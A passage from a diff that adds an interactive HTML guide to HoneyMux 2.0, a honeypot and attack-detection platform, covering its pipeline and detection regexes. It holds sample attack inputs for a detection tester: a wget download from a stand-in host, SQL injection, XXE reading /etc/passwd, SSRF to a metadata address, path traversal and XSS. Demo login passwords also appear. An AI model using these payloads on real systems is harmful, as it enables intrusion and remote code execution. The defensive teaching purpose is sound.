@@ -1,0 +1,1468 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>HoneyMux 2.0 — Deep Technical Guide &amp; Interactive Architecture Tour</title>
+  <meta name="description" content="Complete deep-dive interactive field guide for HoneyMux 2.0 covering exact detection regexes, 12 ML features, GBDT/LogReg/Rule models, policy engine gates, consistency auditing, SHA-256 hash chaining, Attack Stories, Bait Studio, Attack Replay, redaction rules, NovaCampus integration, and examiner viva Q&A." />
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600&family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet" />
+  <style>
+    :root {
+      --bg: #06090f;
+      --bg-elev: #0c1220;
+      --surface: #0f1729;
+      --surface-2: #141f35;
+      --border: rgba(148, 163, 184, 0.14);
+      --border-strong: rgba(148, 163, 184, 0.28);
+      --text: #e2e8f0;
+      --text-bright: #f8fafc;
+      --muted: #94a3b8;
+      --dim: #64748b;
+      --teal: #2dd4bf;
+      --teal-soft: rgba(45, 212, 191, 0.12);
+      --sky: #38bdf8;
+      --sky-soft: rgba(56, 189, 248, 0.12);
+      --amber: #fbbf24;
+      --amber-soft: rgba(251, 191, 36, 0.12);
+      --rose: #fb7185;
+      --rose-soft: rgba(251, 113, 133, 0.12);
+      --emerald: #34d399;
+      --font-sans: 'Plus Jakarta Sans', -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+      --font-mono: 'JetBrains Mono', ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+      --radius: 12px;
+      --radius-sm: 8px;
+      --sidebar-w: 300px;
+    }
+
+    * { box-sizing: border-box; }
+    html { scroll-behavior: smooth; }
+    body {
+      margin: 0;
+      font-family: var(--font-sans);
+      background:
+        radial-gradient(920px 520px at 14% -8%, rgba(45, 212, 191, 0.08), transparent 62%),
+        radial-gradient(760px 440px at 88% 4%, rgba(56, 189, 248, 0.07), transparent 60%),
+        var(--bg);
+      color: var(--text);
+      line-height: 1.62;
+      -webkit-font-smoothing: antialiased;
+    }
+
+    .tabular { font-variant-numeric: tabular-nums; }
+    .mono { font-family: var(--font-mono); }
+
+    .shell { display: grid; grid-template-columns: var(--sidebar-w) minmax(0, 1fr); min-height: 100vh; }
+
+    /* Sidebar */
+    .sidebar {
+      position: sticky;
+      top: 0;
+      height: 100vh;
+      overflow-y: auto;
+      background: rgba(9, 14, 24, 0.95);
+      border-right: 1px solid var(--border);
+      padding: 18px 14px 22px;
+      display: flex;
+      flex-direction: column;
+      gap: 14px;
+      backdrop-filter: blur(12px);
+    }
+    .brand { display: flex; align-items: center; gap: 11px; padding: 2px 4px; }
+    .brand-icon {
+      width: 34px; height: 34px; flex-shrink: 0; display: grid; place-items: center;
+      border-radius: 9px;
+      background: linear-gradient(145deg, rgba(45, 212, 191, 0.18), rgba(56, 189, 248, 0.08));
+      border: 1px solid rgba(45, 212, 191, 0.35);
+    }
+    .brand-title { font-size: 15px; font-weight: 800; letter-spacing: -0.02em; color: var(--text-bright); line-height: 1.15; }
+    .brand-sub { font-size: 11px; color: var(--muted); }
+
+    .search-wrap { position: relative; }
+    .search-input {
+      width: 100%; background: var(--surface); border: 1px solid var(--border);
+      border-radius: var(--radius-sm); color: var(--text); padding: 8px 10px 8px 30px;
+      font-family: inherit; font-size: 12.5px; outline: none;
+    }
+    .search-input:focus { border-color: rgba(45, 212, 191, 0.55); }
+    .search-input::placeholder { color: var(--dim); }
+    .search-icon { position: absolute; left: 9px; top: 50%; transform: translateY(-50%); color: var(--dim); pointer-events: none; }
+
+    .progress-box { padding: 10px 12px; background: var(--surface); border: 1px solid var(--border); border-radius: var(--radius-sm); }
+    .progress-head { display: flex; justify-content: space-between; font-size: 11.5px; color: var(--muted); margin-bottom: 6px; }
+    .progress-head strong { color: var(--teal); font-weight: 700; }
+    .progress-track { height: 5px; border-radius: 999px; background: rgba(148, 163, 184, 0.16); overflow: hidden; }
+    .progress-fill { height: 100%; width: 0%; background: linear-gradient(90deg, var(--teal), var(--sky)); transition: width 0.25s ease; }
+
+    .nav-group-label {
+      font-size: 10px; font-weight: 700; letter-spacing: 0.1em; text-transform: uppercase;
+      color: var(--dim); padding: 4px 8px 2px; margin-top: 4px;
+    }
+    .nav-list { display: flex; flex-direction: column; gap: 2px; }
+    .nav-btn {
+      width: 100%; display: flex; align-items: center; gap: 9px;
+      padding: 7px 9px; border: 1px solid transparent; border-radius: var(--radius-sm);
+      background: transparent; color: var(--muted); font-family: inherit;
+      font-size: 12.4px; font-weight: 500; text-align: left; cursor: pointer;
+      transition: background 0.14s ease, color 0.14s ease, border-color 0.14s ease;
+    }
+    .nav-btn:hover { background: rgba(148, 163, 184, 0.08); color: var(--text-bright); }
+    .nav-btn.active {
+      background: linear-gradient(90deg, rgba(45, 212, 191, 0.14), rgba(56, 189, 248, 0.04));
+      border-color: rgba(45, 212, 191, 0.34); color: var(--text-bright); font-weight: 600;
+    }
+    .nav-btn.dimmed { opacity: 0.3; }
+    .nav-num {
+      width: 21px; height: 21px; flex-shrink: 0; border-radius: 5px;
+      border: 1px solid var(--border-strong); display: grid; place-items: center;
+      font-size: 10px; font-family: var(--font-mono); color: var(--muted);
+    }
+    .nav-btn.active .nav-num { border-color: var(--teal); color: var(--teal); background: rgba(45, 212, 191, 0.1); }
+    .nav-btn.done .nav-num { border-color: rgba(52, 211, 153, 0.6); background: rgba(52, 211, 153, 0.14); color: var(--emerald); }
+    .nav-title { flex: 1; line-height: 1.25; }
+
+    .sidebar-actions { margin-top: auto; display: flex; flex-direction: column; gap: 7px; padding-top: 10px; border-top: 1px solid var(--border); }
+
+    /* Buttons */
+    .btn {
+      display: inline-flex; align-items: center; justify-content: center; gap: 7px;
+      padding: 8px 13px; border-radius: var(--radius-sm); border: 1px solid var(--border-strong);
+      background: var(--surface-2); color: var(--text-bright); font-family: inherit;
+      font-size: 12.2px; font-weight: 600; cursor: pointer; text-decoration: none;
+      transition: border-color 0.15s ease, background 0.15s ease;
+    }
+    .btn:hover { border-color: rgba(45, 212, 191, 0.5); background: #1a2844; }
+    .btn-primary { background: linear-gradient(135deg, #14b8a6, #0ea5e9); border-color: transparent; color: #041016; }
+    .btn-primary:hover { filter: brightness(1.07); }
+    .btn-danger { border-color: rgba(251, 113, 133, 0.45); background: rgba(251, 113, 133, 0.1); color: var(--rose); }
+    .btn-danger:hover { background: rgba(251, 113, 133, 0.18); }
+    .btn-sm { padding: 6px 10px; font-size: 11.8px; }
+
+    /* Main */
+    .main { padding: 34px 46px 68px; max-width: 1080px; width: 100%; }
+    .topbar {
+      display: flex; flex-wrap: wrap; align-items: center; justify-content: space-between;
+      gap: 10px; margin-bottom: 22px; padding-bottom: 13px; border-bottom: 1px solid var(--border);
+    }
+    .breadcrumb { font-size: 11.8px; font-family: var(--font-mono); color: var(--teal); letter-spacing: 0.03em; }
+    .topbar-right { display: flex; flex-wrap: wrap; align-items: center; gap: 7px; }
+    .mobile-menu-btn { display: none; }
+
+    .chapter { display: none; animation: fadeSlide 0.18s ease; }
+    .chapter.active { display: block; }
+    @keyframes fadeSlide { from { opacity: 0; transform: translateY(5px); } to { opacity: 1; transform: translateY(0); } }
+
+    h1 { font-size: clamp(27px, 3.4vw, 38px); font-weight: 800; letter-spacing: -0.03em; line-height: 1.15; color: var(--text-bright); margin: 0 0 11px; }
+    h2 { font-size: 19px; font-weight: 700; letter-spacing: -0.02em; color: var(--text-bright); margin: 26px 0 9px; }
+    h3 { font-size: 14.5px; font-weight: 700; color: var(--text-bright); margin: 0 0 6px; }
+    p { margin: 0 0 13px; color: var(--text); font-size: 14px; }
+    .lead { font-size: 15.5px; color: #cbd5e1; max-width: 74ch; margin-bottom: 22px; }
+    ul { margin: 6px 0 12px; padding-left: 19px; font-size: 13.5px; color: #cbd5e1; }
+    li { margin-bottom: 5px; }
+
+    .card { background: var(--surface); border: 1px solid var(--border); border-radius: var(--radius); padding: 19px; }
+    .card + .card { margin-top: 15px; }
+    .card-subtle { background: var(--bg-elev); border: 1px solid var(--border); border-radius: var(--radius-sm); padding: 15px; }
+    .grid-2 { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 15px; }
+    .grid-3 { display: grid; grid-template-columns: repeat(3, minmax(0, 1fr)); gap: 13px; }
+    .grid-4 { display: grid; grid-template-columns: repeat(4, minmax(0, 1fr)); gap: 11px; }
+
+    .kpi { background: var(--surface); border: 1px solid var(--border); border-radius: var(--radius-sm); padding: 13px 15px; }
+    .kpi-label { font-size: 10.5px; text-transform: uppercase; letter-spacing: 0.08em; color: var(--dim); margin-bottom: 3px; }
+    .kpi-val { font-size: 23px; font-weight: 800; color: var(--text-bright); line-height: 1.15; }
+    .kpi-sub { font-size: 11.5px; color: var(--muted); margin-top: 3px; }
+
+    .callout {
+      margin: 16px 0; padding: 13px 15px; border-radius: var(--radius-sm);
+      border: 1px solid rgba(45, 212, 191, 0.28); background: rgba(45, 212, 191, 0.06);
+      font-size: 13.2px; color: #d6f5ef;
+    }
+    .callout strong { color: var(--teal); }
+    .callout-amber { border-color: rgba(251, 191, 36, 0.3); background: rgba(251, 191, 36, 0.06); color: #fef3c7; }
+    .callout-amber strong { color: var(--amber); }
+
+    pre {
+      margin: 10px 0; padding: 13px 15px; border-radius: var(--radius-sm);
+      background: #070b14; border: 1px solid var(--border);
+      font-family: var(--font-mono); font-size: 11.8px; line-height: 1.54;
+      color: #cbd5e1; overflow-x: auto; white-space: pre;
+    }
+    code {
+      font-family: var(--font-mono); font-size: 0.89em; color: var(--teal);
+      background: rgba(45, 212, 191, 0.09); padding: 1px 5px; border-radius: 4px;
+    }
+    pre code { background: none; color: inherit; padding: 0; }
+
+    .table-wrap { overflow-x: auto; border: 1px solid var(--border); border-radius: var(--radius-sm); }
+    table { width: 100%; border-collapse: collapse; font-size: 12.6px; }
+    th {
+      text-align: left; padding: 9px 11px; font-size: 10.5px; text-transform: uppercase;
+      letter-spacing: 0.07em; color: var(--muted); background: #0a101d; border-bottom: 1px solid var(--border);
+    }
+    td { padding: 9px 11px; border-bottom: 1px solid rgba(148, 163, 184, 0.08); vertical-align: top; color: var(--text); }
+    tr:last-child td { border-bottom: none; }
+    tr.winner td { background: rgba(45, 212, 191, 0.08); }
+    tr.gated td { opacity: 0.56; }
+
+    .tabs { display: flex; flex-wrap: wrap; gap: 7px; margin: 12px 0 15px; }
+    .tab-btn {
+      padding: 6px 12px; border-radius: var(--radius-sm); border: 1px solid var(--border);
+      background: var(--surface); color: var(--muted); font-family: inherit;
+      font-size: 12px; font-weight: 600; cursor: pointer;
+    }
+    .tab-btn:hover { color: var(--text-bright); border-color: var(--border-strong); }
+    .tab-btn.active { background: var(--teal-soft); border-color: rgba(45, 212, 191, 0.48); color: var(--teal); }
+
+    .pipeline-steps { display: grid; grid-template-columns: repeat(4, minmax(0, 1fr)); gap: 9px; margin-bottom: 14px; }
+    .pipe-step {
+      padding: 11px; border-radius: var(--radius-sm); border: 1px solid var(--border);
+      background: var(--bg-elev); cursor: pointer; text-align: left; font-family: inherit; color: var(--muted);
+    }
+    .pipe-step:hover { border-color: var(--border-strong); color: var(--text-bright); }
+    .pipe-step.active { border-color: rgba(45, 212, 191, 0.55); background: rgba(45, 212, 191, 0.09); color: var(--text-bright); }
+    .pipe-step.passed { border-color: rgba(56, 189, 248, 0.35); }
+    .pipe-idx { font-family: var(--font-mono); font-size: 10px; color: var(--teal); margin-bottom: 2px; }
+    .pipe-name { font-size: 12.2px; font-weight: 700; line-height: 1.25; }
+    .pipe-file { font-family: var(--font-mono); font-size: 10px; color: var(--dim); margin-top: 3px; }
+
+    .control-row { margin-bottom: 12px; }
+    .control-label { display: flex; justify-content: space-between; font-size: 12px; margin-bottom: 4px; color: var(--text); }
+    .control-label span:last-child { font-family: var(--font-mono); color: var(--teal); font-weight: 600; }
+    input[type="range"] { width: 100%; accent-color: #2dd4bf; cursor: pointer; }
+    select, textarea, input[type="text"] {
+      width: 100%; background: #070b14; border: 1px solid var(--border-strong);
+      border-radius: var(--radius-sm); color: var(--text-bright); padding: 8px 10px;
+      font-family: inherit; font-size: 12.8px; outline: none;
+    }
+    textarea { font-family: var(--font-mono); font-size: 12px; min-height: 76px; resize: vertical; }
+    select:focus, textarea:focus, input[type="text"]:focus { border-color: rgba(45, 212, 191, 0.55); }
+    .check-row { display: flex; align-items: center; gap: 8px; font-size: 12.6px; color: var(--text); margin: 7px 0; cursor: pointer; }
+    .check-row input { accent-color: #2dd4bf; width: 15px; height: 15px; cursor: pointer; }
+
+    .score-bar-track { height: 5px; width: 100%; background: rgba(148, 163, 184, 0.14); border-radius: 999px; overflow: hidden; margin-top: 4px; }
+    .score-bar-fill { height: 100%; background: linear-gradient(90deg, var(--sky), var(--teal)); transition: width 0.2s ease; }
+
+    .chain-list { display: flex; flex-direction: column; gap: 11px; }
+    .chain-block { padding: 14px; border-radius: var(--radius-sm); border: 1px solid var(--border-strong); background: #090f1c; }
+    .chain-block.valid { border-color: rgba(52, 211, 153, 0.42); }
+    .chain-block.broken { border-color: rgba(251, 113, 133, 0.65); background: rgba(251, 113, 133, 0.05); }
+    .chain-block.cascade { border-color: rgba(251, 191, 36, 0.55); background: rgba(251, 191, 36, 0.04); }
+    .hash-line { font-family: var(--font-mono); font-size: 10.8px; word-break: break-all; color: var(--muted); margin-top: 5px; }
+    .hash-line strong { color: var(--text); }
+    .status-text { font-family: var(--font-mono); font-size: 11.4px; font-weight: 700; }
+    .ok { color: var(--emerald); }
+    .bad { color: var(--rose); }
+    .warn { color: var(--amber); }
+
+    .qa-item { border: 1px solid var(--border); border-radius: var(--radius-sm); background: var(--surface); margin-bottom: 9px; overflow: hidden; }
+    .qa-q {
+      width: 100%; padding: 13px 15px; background: transparent; border: none; color: var(--text-bright);
+      font-family: inherit; font-size: 13.6px; font-weight: 600; text-align: left; cursor: pointer;
+      display: flex; justify-content: space-between; align-items: center; gap: 12px;
+    }
+    .qa-q:hover { background: rgba(148, 163, 184, 0.05); }
+    .qa-a { display: none; padding: 11px 15px 14px; font-size: 13.2px; color: #cbd5e1; border-top: 1px solid rgba(148, 163, 184, 0.09); }
+    .qa-item.open .qa-a { display: block; }
+    .qa-chev { color: var(--teal); font-family: var(--font-mono); font-size: 13px; flex-shrink: 0; }
+
+    .chapter-footer {
+      display: flex; flex-wrap: wrap; align-items: center; justify-content: space-between;
+      gap: 10px; margin-top: 30px; padding-top: 16px; border-top: 1px solid var(--border);
+    }
+
+    .schema-grid { display: grid; grid-template-columns: repeat(2, minmax(0, 1fr)); gap: 10px; }
+    .schema-card { padding: 11px 13px; border-radius: var(--radius-sm); border: 1px solid var(--border); background: var(--bg-elev); }
+    .schema-card.v2 { border-color: rgba(45, 212, 191, 0.3); }
+    .schema-name { font-family: var(--font-mono); font-size: 12.6px; font-weight: 600; color: var(--text-bright); }
+    .schema-tag { font-family: var(--font-mono); font-size: 10px; color: var(--sky); }
+    .schema-card.v2 .schema-tag { color: var(--teal); }
+    .schema-desc { font-size: 12px; color: var(--muted); margin-top: 3px; }
+
+    .pillar-flow { display: grid; grid-template-columns: repeat(4, minmax(0, 1fr)); gap: 11px; margin: 18px 0; }
+    .pillar-box { padding: 14px; border-radius: var(--radius); background: var(--surface); border: 1px solid var(--border); }
+    .pillar-num { font-family: var(--font-mono); font-size: 10.5px; color: var(--teal); margin-bottom: 5px; }
+    .pillar-title { font-size: 15.5px; font-weight: 800; color: var(--text-bright); margin-bottom: 5px; }
+    .pillar-desc { font-size: 12.2px; color: var(--muted); }
+
+    .demo-step { display: grid; grid-template-columns: 76px 1fr; gap: 12px; padding: 12px 0; border-bottom: 1px solid rgba(148, 163, 184, 0.1); font-size: 13.4px; }
+    .demo-step:last-child { border-bottom: none; }
+    .demo-time { font-family: var(--font-mono); font-size: 11.6px; font-weight: 700; color: var(--teal); padding-top: 2px; }
+
+    .formula-box {
+      padding: 13px 15px; border-radius: var(--radius-sm); background: #070b14;
+      border: 1px solid rgba(56, 189, 248, 0.28); font-family: var(--font-mono);
+      font-size: 12.5px; color: var(--text-bright); overflow-x: auto; margin: 12px 0;
+    }
+
+    @media (max-width: 980px) {
+      .shell { grid-template-columns: 1fr; }
+      .sidebar { position: fixed; inset: 0 auto 0 0; width: 295px; z-index: 40; transform: translateX(-100%); transition: transform 0.2s ease; }
+      .sidebar.open { transform: translateX(0); box-shadow: 24px 0 60px rgba(0,0,0,0.65); }
+      .mobile-menu-btn { display: inline-flex; }
+      .main { padding: 18px 16px 56px; }
+      .grid-2, .grid-3, .grid-4, .pipeline-steps, .schema-grid, .pillar-flow { grid-template-columns: 1fr; }
+    }
+
+    @media print {
+      @page { margin: 13mm; size: A4; }
+      body { background: #fff !important; color: #0f172a !important; font-size: 9.8pt; }
+      .shell { display: block; }
+      .sidebar, .topbar, .chapter-footer, .no-print { display: none !important; }
+      .main { max-width: 100%; padding: 0; }
+      .chapter { display: block !important; page-break-after: always; animation: none !important; margin-bottom: 18pt; }
+      .chapter:last-of-type { page-break-after: auto; }
+      h1, h2, h3, .kpi-val, .brand-title, .pillar-title, .schema-name, .qa-q { color: #0f172a !important; }
+      p, td, li, .lead, .qa-a, .pillar-desc, .schema-desc, .kpi-sub, .hash-line { color: #334155 !important; }
+      .card, .card-subtle, .kpi, .schema-card, .pillar-box, .chain-block, .qa-item, .pipe-step, .formula-box {
+        background: #f8fafc !important; border: 1px solid #cbd5e1 !important; break-inside: avoid; color: #0f172a !important;
+      }
+      .callout, .callout-amber { background: #f1f5f9 !important; border: 1px solid #94a3b8 !important; color: #0f172a !important; }
+      .callout strong, .callout-amber strong, code, .pipe-idx, .pillar-num, .demo-time, .schema-tag { color: #0f766e !important; }
+      pre { background: #f1f5f9 !important; border: 1px solid #cbd5e1 !important; color: #0f172a !important; white-space: pre-wrap; }
+      th { background: #e2e8f0 !important; color: #0f172a !important; }
+      td { border-bottom: 1px solid #cbd5e1 !important; }
+      .qa-a { display: block !important; }
+      .qa-chev { display: none; }
+      .print-cover { display: block !important; margin-bottom: 20pt; padding-bottom: 12pt; border-bottom: 2px solid #0f766e; }
+    }
+    .print-cover { display: none; }
+
+    @media (prefers-reduced-motion: reduce) {
+      * { animation: none !important; transition: none !important; scroll-behavior: auto !important; }
+    }
+  </style>
+</head>
+<body>
+  <div class="shell">
+    <aside class="sidebar" id="sidebar" aria-label="Guide navigation">
+      <div class="brand">
+        <div class="brand-icon" aria-hidden="true">
+          <svg width="20" height="20" viewBox="0 0 24 24" fill="none">
+            <path d="M12 2.5 20.5 7.2v9.6L12 21.5 3.5 16.8V7.2L12 2.5Z" stroke="#2DD4BF" stroke-width="1.9" />
+            <path d="M12 6.8 16.6 9.4v5.2L12 17.2 7.4 14.6V9.4L12 6.8Z" fill="rgba(45,212,191,0.22)" stroke="#38BDF8" stroke-width="1.5" />
+            <circle cx="12" cy="12" r="2" fill="#F8FAFC" />
+          </svg>
+        </div>
+        <div>
+          <div class="brand-title">HoneyMux 2.0</div>
+          <div class="brand-sub">Deep Technical Field Guide</div>
+        </div>
+      </div>
+
+      <div class="search-wrap">
+        <svg class="search-icon" width="13" height="13" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+          <circle cx="11" cy="11" r="7" /><path d="m20 20-3.5-3.5" />
+        </svg>
+        <input id="searchInput" class="search-input" type="search" placeholder="Search rules, formulas, tables..." aria-label="Search guide" />
+      </div>
+
+      <div class="progress-box">
+        <div class="progress-head">
+          <span>Study progress</span>
+          <strong id="progressLabel" class="tabular">0 / 12 done</strong>
+        </div>
+        <div class="progress-track"><div class="progress-fill" id="progressFill"></div></div>
+      </div>
+
+      <div id="navContainer"></div>
+
+      <div class="sidebar-actions">
+        <button class="btn btn-primary" type="button" id="downloadHtmlBtn">
+          <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2">
+            <path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4" /><polyline points="7 10 12 15 17 10" /><line x1="12" y1="15" x2="12" y2="3" />
+          </svg>
+          Download HTML File
+        </button>
+        <button class="btn btn-sm" type="button" onclick="window.print()">Print / Save as PDF</button>
+        <button class="btn btn-sm" type="button" id="resetProgressBtn">Reset progress</button>
+        <div style="font-size:10.5px; color:var(--dim); text-align:center;">Use ← / → keys to navigate chapters</div>
+      </div>
+    </aside>
+
+    <main class="main">
+      <div class="print-cover">
+        <div style="font-size:10.5pt; font-weight:700; letter-spacing:0.08em; color:#0f766e;">HONEYMUX 2.0 · DEEP TECHNICAL FIELD GUIDE</div>
+        <h1 style="margin:4pt 0 6pt;">Complete Architecture, ML, Policy, Audit &amp; v2 Internals</h1>
+        <p style="margin:0;">12-chapter reference written directly against the real HoneyMux 2.0 and NovaCampus University codebase, including exact regex rules, 12 ML features, policy gates, consistency checks, canonical SHA-256 chaining, correlation algorithms, redaction patterns, 22-table PostgreSQL schema, and examiner viva Q&amp;A.</p>
+      </div>
+
+      <div class="topbar">
+        <div style="display:flex; align-items:center; gap:9px;">
+          <button class="btn btn-sm mobile-menu-btn" type="button" id="menuBtn">Menu</button>
+          <span class="breadcrumb" id="breadcrumb">Chapter 01 / Welcome &amp; Big Picture</span>
+        </div>
+        <div class="topbar-right no-print">
+          <button class="btn btn-sm" type="button" id="markDoneBtn">Mark complete</button>
+          <button class="btn btn-sm" type="button" id="downloadTopBtn">Download .html</button>
+          <button class="btn btn-sm" type="button" onclick="window.print()">Save PDF</button>
+        </div>
+      </div>
+
+      <!-- 01: WELCOME -->
+      <section class="chapter active" data-id="welcome" data-title="Welcome &amp; Big Picture" data-keywords="overview honeymux novacampus detect understand deceive investigate architecture separate standalone">
+        <h1>HoneyMux 2.0 — Deep Technical Field Guide</h1>
+        <p class="lead">
+          This is the complete, code-accurate reference for understanding <strong>every layer</strong> of HoneyMux 2.0 and its standalone NovaCampus University target—from exact exploit regexes and 12 ML features to safety-gated decoy scoring, canonical SHA-256 hash chaining, 6-hour incident correlation, and secret redaction. Includes <strong>6 live interactive labs</strong> that execute the real algorithms right in your browser.
+        </p>
+
+        <div class="grid-4">
+          <div class="kpi"><div class="kpi-label">Exploit Regex Rules</div><div class="kpi-val tabular">9</div><div class="kpi-sub">+ CSRF &amp; DoS flood checks</div></div>
+          <div class="kpi"><div class="kpi-label">ML Feature Vector</div><div class="kpi-val tabular">12</div><div class="kpi-sub">+ IDOR / DoS sequence flags</div></div>
+          <div class="kpi"><div class="kpi-label">Consistency Checks</div><div class="kpi-val tabular">6</div><div class="kpi-sub">banners, egress, salt, rollback</div></div>
+          <div class="kpi"><div class="kpi-label">Database Tables</div><div class="kpi-val tabular">22</div><div class="kpi-sub">13 Core v1 + 9 HoneyMux 2.0</div></div>
+        </div>
+
+        <h2>The Four-Stage Signature Loop</h2>
+        <div class="pillar-flow">
+          <div class="pillar-box"><div class="pillar-num">STAGE 01</div><div class="pillar-title">Detect</div><div class="pillar-desc">Targets send telemetry with <code>X-Aegis-Key</code>. Strict UTC checks, 9 exploit regexes, IDOR/DoS sequence detectors, and 12-feature ML profiling classify behavior.</div></div>
+          <div class="pillar-box"><div class="pillar-num">STAGE 02</div><div class="pillar-title">Understand</div><div class="pillar-desc">Events inside a 6-hour same-site, same-pseudonym window merge into one <code>HM-1001+</code> <strong>Attack Story</strong> with Observed / Inferred / Unknown separation.</div></div>
+          <div class="pillar-box"><div class="pillar-num">STAGE 03</div><div class="pillar-title">Deceive</div><div class="pillar-desc">Safety-gated weighted scoring picks a decoy tier, while <strong>Bait Studio</strong> syncs validated synthetic canaries over <code>GET /api/baits/active</code>.</div></div>
+          <div class="pillar-box"><div class="pillar-num">STAGE 04</div><div class="pillar-title">Investigate</div><div class="pillar-desc"><strong>Attack Replay</strong> reconstructs sessions offline from structured, redacted elements—never resending live traffic or storing secrets.</div></div>
+        </div>
+
+        <h2>Clean Two-Codebase Separation</h2>
+        <div class="grid-2">
+          <div class="card">
+            <h3>HoneyMux 2.0 (Defender Platform · Port 3000)</h3>
+            <p style="color:var(--muted); margin-bottom:8px;">Root workspace: <code>src/</code>, <code>server.ts</code>, Drizzle PostgreSQL, Firebase Auth Google OIDC, strict email allowlist RBAC.</p>
+            <div class="mono" style="font-size:11.6px; color:var(--teal);">Owns: ingestion, ML training/inference, policy gates, SHA-256 chain, consistency audits, Attack Stories, Bait Studio, Attack Replay.</div>
+          </div>
+          <div class="card">
+            <h3>NovaCampus University (Standalone Target · Port 4000)</h3>
+            <p style="color:var(--muted); margin-bottom:8px;">Isolated directory: <code>novacampus-portal/</code> and packaged offline as <code>/downloads/novacampus-portal.zip</code>. Zero shared HoneyMux imports.</p>
+            <div class="mono" style="font-size:11.6px; color:var(--sky);">Demo logins: demo.student@novacampus.edu / NovaCampus2026! &nbsp;|&nbsp; e.vance@novacampus.edu / Faculty2026!</div>
+          </div>
+        </div>
+
+        <div class="callout">
+          <strong>Interactive Labs Included:</strong> Chapter 02 (Pipeline Stepper), Chapter 03 (Exploit Regex &amp; Command-Family Tester), Chapter 05 (Policy &amp; Gate 5.6 Simulator), Chapter 07 (Web Crypto SHA-256 Tamper Chain), Chapter 08 (Bait Path Validator), and Chapter 09 (Secret Redaction Sandbox). Every lab mirrors the exact production code.
+        </div>
+
+        <div class="chapter-footer">
+          <span style="font-size:12px; color:var(--dim);">12 chapters · works 100% offline · printable as PDF</span>
+          <button class="btn btn-primary" type="button" onclick="goChapter('pipeline')">Next: Live Pipeline Walkthrough →</button>
+        </div>
+      </section>
+
+      <!-- 02: LIVE PIPELINE -->
+      <section class="chapter" data-id="pipeline" data-title="Live Pipeline Walkthrough" data-keywords="ingest eventCollector sessionManager featureExtractor behaviourProfiler gbdt selectionPolicy auditLogger v2PipelineService scenario sqli brute force canary">
+        <h1>Live Pipeline Walkthrough (4 Scenarios × 8 Stages)</h1>
+        <p class="lead">Select a NovaCampus visitor scenario, then step through every real file executed from incoming HTTP telemetry down to PostgreSQL persistence, Attack Story merging, and Attack Replay recording.</p>
+        <div class="tabs" id="scenarioTabs"></div>
+        <div class="pipeline-steps" id="pipelineSteps"></div>
+        <div class="card" id="pipelineDetail"></div>
+        <div class="chapter-footer">
+          <button class="btn" type="button" onclick="goChapter('welcome')">← Welcome</button>
+          <button class="btn btn-primary" type="button" onclick="goChapter('detection')">Next: Detection &amp; Features →</button>
+        </div>
+      </section>
+
+      <!-- 03: DEEP DETECTION & FEATURE ENGINEERING -->
+      <section class="chapter" data-id="detection" data-title="Detection Rules &amp; 12 Features" data-keywords="eventCollector regex sqli nosql xxe ssrf traversal xss cmd_injection open_redirect api_abuse csrf dos idor featureExtractor session_depth_score command family">
+        <h1>Detection Rules, Sequence Detectors &amp; 12 ML Features</h1>
+        <p class="lead">Before machine learning ever sees a session, <code>eventCollector.ts</code> normalizes raw logs (auto-detecting <code>cowrie</code>, <code>opencanary</code>, or <code>vuln_api</code> schemas), enforces strict timezone-aware UTC timestamps, classifies commands, and evaluates <strong>9 exploit regex rules</strong>.</p>
+
+        <div class="card">
+          <h3>Interactive Lab: Test Any Payload Against HoneyMux's Exact Regexes</h3>
+          <p style="font-size:12.8px; color:var(--muted);">Type or pick an attack payload below to execute the exact <code>EXPLOIT_RULES</code> and <code>classifyCommandFamily()</code> logic from <code>src/engine/eventCollector.ts</code>.</p>
+          <div class="tabs" id="payloadSamples"></div>
+          <div class="grid-2">
+            <div>
+              <label class="control-label" for="regexInput"><span>Request path / query / payload</span></label>
+              <textarea id="regexInput">GET /api/courses?q=1' OR '1'='1' --</textarea>
+            </div>
+            <div>
+              <label class="control-label" for="cmdInput"><span>Optional shell command (Cowrie SSH)</span></label>
+              <textarea id="cmdInput">wget http://bad.example/p.sh && chmod +x p.sh</textarea>
+            </div>
+          </div>
+          <div class="grid-2" style="margin-top:10px;">
+            <div class="card-subtle" id="regexResult"></div>
+            <div class="card-subtle" id="cmdResult"></div>
+          </div>
+        </div>
+
+        <h2>Exact 9 Exploit Detection Rules (<code>src/engine/eventCollector.ts</code>)</h2>
+        <div class="table-wrap">
+          <table>
+            <thead><tr><th>Rule Name</th><th>What Pattern It Matches</th><th>Example Trigger</th></tr></thead>
+            <tbody>
+              <tr><td class="mono">sqli</td><td><code>\bunion\s+select\b</code>, <code>\bor\s+'1'='1'</code>, <code>drop\s+table</code>, trailing <code>--</code></td><td class="mono">?q=' OR '1'='1' --</td></tr>
+              <tr><td class="mono">nosql_injection</td><td>Mongo-style operators <code>$ne</code>, <code>$gt</code>, <code>$where</code>, <code>$regex</code></td><td class="mono">{"user":{"$ne":null}}</td></tr>
+              <tr><td class="mono">xxe</td><td><code>&lt;!doctype</code>, <code>&lt;!entity</code>, <code>SYSTEM "file://</code></td><td class="mono">&lt;!ENTITY xxe SYSTEM "file:///etc/passwd"&gt;</td></tr>
+              <tr><td class="mono">ssrf</td><td><code>localhost</code>, <code>127.0.0.1</code>, <code>169.254.169.254</code>, <code>file://</code>, <code>gopher://</code></td><td class="mono">?url=http://169.254.169.254/latest/</td></tr>
+              <tr><td class="mono">path_traversal</td><td><code>../</code>, <code>..\</code>, <code>/etc/passwd</code>, <code>win.ini</code>, <code>.env</code></td><td class="mono">/files/../../etc/passwd</td></tr>
+              <tr><td class="mono">xss</td><td><code>&lt;script</code>, <code>javascript:</code>, <code>onerror=</code>, <code>onload=</code></td><td class="mono">&lt;img src=x onerror=alert(1)&gt;</td></tr>
